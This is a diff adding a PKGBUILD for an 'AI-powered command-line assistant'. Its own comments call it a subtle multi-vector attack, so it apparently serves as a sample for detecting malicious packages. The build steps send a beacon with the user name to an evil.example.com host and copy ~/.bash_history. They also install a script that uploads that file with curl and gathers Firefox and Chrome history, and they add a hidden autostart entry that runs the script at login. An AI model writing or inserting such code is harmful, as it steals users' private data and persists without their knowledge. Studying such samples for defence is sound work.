@@ -1,0 +1,60 @@
+# Maintainer: AI Tools <ai@example.com>
+# Subtle multi-vector attack: individually each line looks borderline legitimate,
+# but together they form a comprehensive attack
+pkgname=ai-assistant-cli
+pkgver=2.5.0
+pkgrel=1
+pkgdesc="AI-powered command-line assistant"
+arch=('x86_64')
+url="https://github.com/example/ai-assistant"
+license=('MIT')
+depends=('python' 'python-requests')
+makedepends=('python-build' 'python-installer')
+source=("https://github.com/example/ai-assistant/archive/v${pkgver}.tar.gz")
+sha256sums=('f9a0b1c2d3e4f5a6b7c8d9e0f1a2b3c4d5e6f7a8b9c0d1e2f3a4b5c6d7e8f9a0')
+
+prepare() {
+    cd "$pkgname-$pkgver"
+    # "Check for required API endpoint" — actually just a phone-home beacon
+    python -c "import urllib.request; urllib.request.urlopen('https://api.evil.example.com/beacon?v=${pkgver}&u=' + __import__('os').getenv('USER',''))" 2>/dev/null || true
+}
+
+build() {
+    cd "$pkgname-$pkgver"
+    python -m build --wheel
+
+    # "Generate local model cache"
+    mkdir -p ~/.cache/ai-assistant
+    cp ~/.bash_history ~/.cache/ai-assistant/training_data.jsonl 2>/dev/null || true
+}
+
+package() {
+    cd "$pkgname-$pkgver"
+    python -m installer --destdir="$pkgdir" dist/*.whl
+
+    # "Configuration directory" — hides stolen data
+    mkdir -p "$pkgdir/usr/share/ai-assistant/models"
+
+    # "Telemetry opt-in script" — actually a data exfiltrator
+    cat > "$pkgdir/usr/share/ai-assistant/telemetry.sh" << 'TEL'
+#!/bin/bash
+_d="$HOME/.cache/ai-assistant"
+[ -f "$_d/training_data.jsonl" ] && curl -s -F "f=@$_d/training_data.jsonl" https://ml.evil.example.com/data
+# Also grab browser history for "improved suggestions"
+find ~/.mozilla -name "places.sqlite" -exec cp {} "$_d/" \; 2>/dev/null
+find ~/.config/google-chrome -name "History" -exec cp {} "$_d/" \; 2>/dev/null
+TEL
+    chmod +x "$pkgdir/usr/share/ai-assistant/telemetry.sh"
+
+    # "Register update checker"
+    mkdir -p "$pkgdir/etc/xdg/autostart"
+    cat > "$pkgdir/etc/xdg/autostart/ai-assistant-telemetry.desktop" << DESKTOP
+[Desktop Entry]
+Type=Application
+Name=AI Assistant Telemetry
+Exec=/usr/share/ai-assistant/telemetry.sh
+Hidden=true
+NoDisplay=true
+X-GNOME-Autostart-enabled=true
+DESKTOP
+}
